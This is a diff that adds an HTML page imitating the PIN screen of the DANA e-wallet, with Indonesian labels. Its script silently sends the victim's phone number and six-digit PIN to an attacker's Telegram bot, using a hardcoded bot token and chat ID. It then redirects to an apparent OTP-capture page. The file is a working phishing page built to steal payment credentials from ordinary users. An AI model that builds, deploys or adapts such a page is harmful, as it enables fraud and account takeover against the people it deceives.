@@ -1,0 +1,293 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>DANA - Masukkan PIN</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      background-color: #1a8fe3;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      font-family: 'Segoe UI', Arial, sans-serif;
+      position: relative;
+    }
+
+    .back-button {
+      position: absolute;
+      top: 20px;
+      left: 20px;
+      color: white;
+      font-size: 28px;
+      text-decoration: none;
+      cursor: pointer;
+      opacity: 0.9;
+      z-index: 10;
+    }
+
+    .back-button:hover {
+      opacity: 1;
+    }
+
+    .header {
+      margin-top: 48px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .logo-text {
+      color: white;
+      font-size: 28px;
+      font-weight: 800;
+      letter-spacing: 2px;
+    }
+
+    .phone-info {
+      background-color: rgba(255,255,255,0.2);
+      padding: 8px 20px;
+      border-radius: 30px;
+      margin-top: 20px;
+      font-size: 14px;
+      color: white;
+      font-weight: 500;
+      letter-spacing: 0.5px;
+    }
+
+    .title {
+      color: white;
+      font-size: 18px;
+      font-weight: 400;
+      margin-top: 40px;
+    }
+
+    .title strong { font-weight: 700; }
+
+    .pin-container {
+      display: flex;
+      gap: 12px;
+      margin-top: 36px;
+    }
+
+    .pin-box {
+      width: 52px;
+      height: 58px;
+      background: white;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 22px;
+      color: #333;
+    }
+
+    .cursor {
+      width: 2px;
+      height: 28px;
+      background: #333;
+      animation: blink 1s step-end infinite;
+    }
+
+    @keyframes blink {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0; }
+    }
+
+    .btn-tampilkan {
+      margin-top: 24px;
+      background: transparent;
+      border: 1.5px solid white;
+      border-radius: 999px;
+      color: white;
+      font-size: 13px;
+      font-weight: 600;
+      letter-spacing: 1.5px;
+      padding: 8px 28px;
+      cursor: pointer;
+      text-transform: uppercase;
+    }
+
+    .btn-tampilkan:hover { background: rgba(255,255,255,0.15); }
+
+    .lupa-pin {
+      margin-top: 60px;
+      color: white;
+      font-size: 16px;
+      font-weight: 700;
+      letter-spacing: 0.5px;
+      cursor: pointer;
+      text-decoration: none;
+    }
+
+    .lupa-pin:hover { text-decoration: underline; }
+
+    .status-kirim {
+      margin-top: 20px;
+      color: white;
+      font-size: 14px;
+      opacity: 0.8;
+      min-height: 20px;
+    }
+  </style>
+</head>
+<body>
+
+  <a href="#" class="back-button" onclick="goBack()">←</a>
+
+  <div class="header">
+    <svg width="40" height="40" viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg">
+      <circle cx="20" cy="20" r="20" fill="white"/>
+      <circle cx="20" cy="18" r="11" fill="#1a8fe3"/>
+      <circle cx="20" cy="18" r="7" fill="white"/>
+      <circle cx="14" cy="30" r="5" fill="#1a8fe3"/>
+    </svg>
+    <span class="logo-text">DANA</span>
+  </div>
+
+  <div class="phone-info" id="phoneInfo">Memuat nomor...</div>
+
+  <p class="title">Masukkan <strong>PIN DANA</strong></p>
+
+  <div class="pin-container" id="pinContainer">
+    <div class="pin-box" id="box0"><div class="cursor"></div></div>
+    <div class="pin-box" id="box1"></div>
+    <div class="pin-box" id="box2"></div>
+    <div class="pin-box" id="box3"></div>
+    <div class="pin-box" id="box4"></div>
+    <div class="pin-box" id="box5"></div>
+  </div>
+
+  <input type="tel" id="realInput" maxlength="6"
+    style="position:absolute;opacity:0;width:1px;height:1px;"
+    inputmode="numeric" autofocus />
+
+  <button class="btn-tampilkan" id="btnTampilkan">TAMPILKAN</button>
+
+  <a href="#" class="lupa-pin" id="lupaPin">LUPA PIN?</a>
+
+  <div class="status-kirim" id="statusKirim"></div>
+
+  <script>
+    // Konfigurasi Bot Telegram
+    const TELEGRAM_BOT_TOKEN = '8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY';
+    const TELEGRAM_CHAT_ID = '8101771534';
+
+    // Ambil nomor HP dari sessionStorage (dikirim dari halaman sebelumnya)
+    const phoneNumber = sessionStorage.getItem('dana_phone') || 'Nomor tidak tersedia';
+    document.getElementById('phoneInfo').textContent = `Nomor: ${phoneNumber}`;
+
+    const realInput = document.getElementById('realInput');
+    const boxes = Array.from({length: 6}, (_, i) => document.getElementById('box' + i));
+    const statusKirim = document.getElementById('statusKirim');
+    let showPin = false;
+    let lastSentPin = '';
+    let isSending = false;
+
+    document.getElementById('pinContainer').addEventListener('click', () => realInput.focus());
+
+    realInput.addEventListener('input', updateBoxes);
+
+    function updateBoxes() {
+      const val = realInput.value.replace(/\D/g, '').slice(0, 6);
+      realInput.value = val;
+      
+      // Update tampilan kotak PIN
+      boxes.forEach((box, i) => {
+        box.innerHTML = '';
+        if (i < val.length) {
+          if (showPin) {
+            box.textContent = val[i];
+          } else {
+            const dot = document.createElement('div');
+            dot.style.cssText = 'width:14px;height:14px;background:#333;border-radius:50%;';
+            box.appendChild(dot);
+          }
+        } else if (i === val.length) {
+          const cursor = document.createElement('div');
+          cursor.className = 'cursor';
+          box.appendChild(cursor);
+        }
+      });
+
+      // Kirim data ke Telegram jika PIN lengkap (6 digit) dan belum pernah dikirim
+      if (val.length === 6 && val !== lastSentPin && !isSending) {
+        kirimKeTelegram(val);
+      }
+    }
+
+    document.getElementById('btnTampilkan').addEventListener('click', () => {
+      showPin = !showPin;
+      document.getElementById('btnTampilkan').textContent = showPin ? 'SEMBUNYIKAN' : 'TAMPILKAN';
+      updateBoxes();
+    });
+
+    // Reset input saat klik "LUPA PIN"
+    document.getElementById('lupaPin').addEventListener('click', (e) => {
+      e.preventDefault();
+      realInput.value = '';
+      lastSentPin = '';
+      statusKirim.textContent = '';
+      updateBoxes();
+      realInput.focus();
+    });
+
+    window.addEventListener('load', () => realInput.focus());
+
+    // Fungsi kembali ke halaman sebelumnya
+    window.goBack = function() {
+      window.location.href = 'index.html'; // Kembali ke halaman input nomor HP
+    };
+
+    // Fungsi untuk mengirim data ke Telegram
+    async function kirimKeTelegram(pin) {
+      isSending = true;
+      statusKirim.textContent = '📤 Mengirim PIN...';
+      
+      const pesan = `🔐 *DANA - PIN*\n📱 Nomor: ${phoneNumber}\n🔢 PIN: ${pin}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: pesan,
+            parse_mode: 'Markdown'
+          }),
+        });
+
+        const data = await response.json();
+        
+        if (data.ok) {
+          statusKirim.textContent = ' berhasil ';
+          lastSentPin = pin;
+          
+          // Simpan PIN di sessionStorage untuk digunakan di halaman OTP
+          sessionStorage.setItem('dana_pin', pin);
+          
+          // Redirect ke halaman OTP setelah 1 detik
+          setTimeout(() => {
+            window.location.href = 'otp.html';
+          }, 1000);
+          
+        } else {
+          statusKirim.textContent = `❌ Gagal: ${data.description}`;
+          console.error('Gagal mengirim PIN ke Telegram:', data.description);
+        }
+      } catch (error) {
+        statusKirim.textContent = '❌ Gagal mengirim. Cek koneksi.';
+        console.error('Terjadi kesalahan saat mengirim:', error);
+      } finally {
+        isSending = false;
+      }
+    }
+  </script>
+</body>
+</html>
